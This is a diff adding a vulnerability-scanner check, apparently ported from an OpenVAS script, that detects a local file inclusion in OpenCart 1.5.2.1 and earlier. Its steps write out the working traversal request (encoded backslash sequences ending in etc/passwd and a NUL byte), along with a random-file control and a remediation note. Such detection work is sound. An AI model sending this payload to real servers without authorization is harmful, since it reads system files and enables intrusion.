@@ -1,0 +1,89 @@
+# OpenCart <= 1.5.2.1 index.php route local file inclusion (no CVE)
+#
+# OpenCart 1.5.2.1 and earlier build the controller file name from the route parameter of index.php without
+# stripping directory separators, so a route made of "..\" sequences ending in a file name and a NUL byte
+# makes the page include and print that file (on Windows hosts "..\" climbs out; the NASL port also tries it
+# on a Linux path).
+#
+# Detection (QoD 75, read-only): GET <dir>/index.php?route=..%5C (x9) etc/passwd %00 must come back with a
+# passwd line ("root:...:0:0"), under the site root, /opencart and /shop. Control: the same request for a
+# random absent file under etc must NOT carry such a line. The raw request goes through tcp_connect so the
+# encoded sequences reach the server unchanged. Only a marker name is recorded, never the file content.
+#
+# Ported from OpenVAS/Greenbone NASL 2012/gb_opencart_mult_vuln.nasl (GPL-2.0-only);
+# improvement: a random-absent-file control.
+uid: aac79090-e4d4-4913-9cc3-cd7098da6f9c
+name: "OpenCart index.php route local file inclusion"
+description: |
+  OpenCart 1.5.2.1 and earlier do not strip directory separators from the route parameter of index.php, which
+  lets a remote attacker include and read local files.
+
+  This check sends GET index.php?route= followed by repeated "..%5C" sequences, the file name etc/passwd and a
+  NUL byte, using a raw socket so the encoded sequences reach the server unchanged, at the site root,
+  /opencart and /shop. The finding is reported when the reply carries a passwd line (root:...:0:0) while the
+  same request for a random absent file under etc does not. Only a marker name is recorded.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [opencart, php, lfi, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: rnd
+    code: |
+      #{ name: "noctis" + rand_str(10) }
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+    loop:
+      over: ["", "/opencart", "/shop"]
+      var: oc_dir
+
+  - id: init-lfi
+    action: set_var
+    var_name: lfi
+    var_value: {connected: false, banner: ""}
+
+  - id: ctl
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{oc_dir}}/index.php?route=..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5Cetc/{{rnd.name}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: lfi
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{oc_dir}}/index.php?route=..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5Cetc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && !ereg("root:.*:0:0", ctl.banner)'
+    store_as: lfi
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(lfi.banner) == "string" { lfi.banner } else { "" };
+      #{ ok: ereg("root:.*:0:0", b) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "OpenCart index.php route local file inclusion"
+        description: "A request for index.php with a route of ..%5C sequences ending in etc/passwd returned a passwd line, while the same request for a random absent file did not: local files can be included."
+        remediation: "Update OpenCart to a release newer than 1.5.2.1, which validates the route parameter."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{oc_dir}}/index.php?route=..%5C..%5C..%5C(x9)etc/passwd%00 returned a passwd line (root:...:0:0); the random-file control did not"
+      stop: true
